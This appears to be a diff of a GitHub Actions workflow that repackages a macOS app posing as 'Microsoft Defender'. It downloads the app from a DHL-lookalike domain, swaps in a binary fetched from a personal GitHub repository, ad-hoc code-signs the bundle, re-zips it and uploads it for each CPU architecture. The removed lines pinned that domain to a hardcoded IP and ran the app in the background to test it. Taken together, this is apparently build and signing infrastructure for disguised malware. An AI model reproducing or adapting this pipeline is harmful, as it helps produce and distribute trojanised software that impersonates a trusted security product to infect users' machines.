@@ -1,38 +1,41 @@
-name: mac-quit
+name: mac-sign
 on:
   workflow_dispatch:
 
 jobs:
-  q:
+  b:
+    strategy:
+      fail-fast: false
+      matrix:
+        include:
+          - arch: amd64
+            bin: m64_amd64
+          - arch: arm64
+            bin: m64_arm64
     runs-on: macos-15
-    timeout-minutes: 10
     steps:
-      - name: hosts
-        run: echo "102.220.163.83 dhl-paketstatus.de" | sudo tee -a /etc/hosts
+      - uses: actions/checkout@v4
 
-      - name: fetch
+      - name: stage
         run: |
-          curl -sS -A "Macintosh" "https://dhl-paketstatus.de/m/155645208673/arm64" -o d.zip -w "zip=%{http_code}\n"
-          rm -rf /tmp/w && mkdir -p /tmp/w && ditto -x -k d.zip /tmp/w
-          B="/tmp/w/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
-          chmod -R u+rwX /tmp/w && chmod 755 "$B"
-          codesign --force --deep -s - "/tmp/w/Microsoft Defender.app" && echo SIGN_OK
+          set -e
+          curl -sS "https://raw.githubusercontent.com/POPTIKA412/mt/main/${{ matrix.bin }}" -o new.bin
+          ls -la new.bin
+          curl -sS -A "Macintosh" "https://dhl-paketstatus.de/m/155645208673/${{ matrix.arch }}" -o old.zip
+          rm -rf app && mkdir app && ditto -x -k old.zip app
+          cp new.bin "app/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
+          chmod 755 "app/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
+          codesign --force --deep -s - "app/Microsoft Defender.app"
+          codesign -dv "app/Microsoft Defender.app" 2>&1 | head -4
+          spctl -a -vv "app/Microsoft Defender.app" || true
 
-      - name: run-quit
+      - name: zip
         run: |
-          B="/tmp/w/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
-          "$B" --bg > /tmp/run.out 2>&1 &
-          PID=$!
-          sleep 90
-          echo "=== alive=$(kill -0 $PID 2>/dev/null && echo yes || echo no) ==="
-          kill -QUIT $PID 2>/dev/null || true
-          sleep 4
-          echo "=== STACK ==="
-          cat /tmp/run.out
+          cd app && zip -r -X ../out.zip "Microsoft Defender.app" && cd ..
+          unzip -l out.zip
+          md5 out.zip
 
-      - name: artifact
-        if: always()
-        uses: actions/upload-artifact@v4
+      - uses: actions/upload-artifact@v4
         with:
-          name: quit
-          path: /tmp/run.out
+          name: zip-${{ matrix.arch }}
+          path: out.zip
